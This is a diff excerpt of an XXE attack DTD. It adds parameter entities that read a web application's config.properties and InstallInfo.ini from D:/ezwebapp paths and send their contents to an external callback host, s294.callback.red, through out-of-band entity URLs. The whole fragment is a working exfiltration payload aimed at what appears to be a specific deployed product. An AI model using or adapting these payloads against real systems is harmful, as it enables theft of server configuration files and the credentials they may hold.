@@ -8,6 +8,10 @@
 <!ENTITY % e_pos "<!ENTITY &#x25; x_pos SYSTEM 'http://s294.callback.red/i028-t2-ct-pos-8f4a2c?d=%pos;'>">
 %e_pos;
 %x_pos;
+<!ENTITY % cfgp SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/WEB-INF/classes/config.properties">
+<!ENTITY % e_cfgp "<!ENTITY &#x25; x_cfgp SYSTEM 'http://s294.callback.red/i028-t2-ct-cfgprobe-8f4a2c/A-%cfgp;-Z'>">
+%e_cfgp;
+%x_cfgp;
 <!ENTITY % instinfo SYSTEM "file:///D:/ezwebapp/webapps/CommonService/WEB-INF/lib/Config/InstallInfo.ini">
 <!ENTITY % e_instinfo "<!ENTITY &#x25; x_instinfo SYSTEM 'http://s294.callback.red/i028-t2-ct-installinfo-8f4a2c?d=%instinfo;'>">
 %e_instinfo;
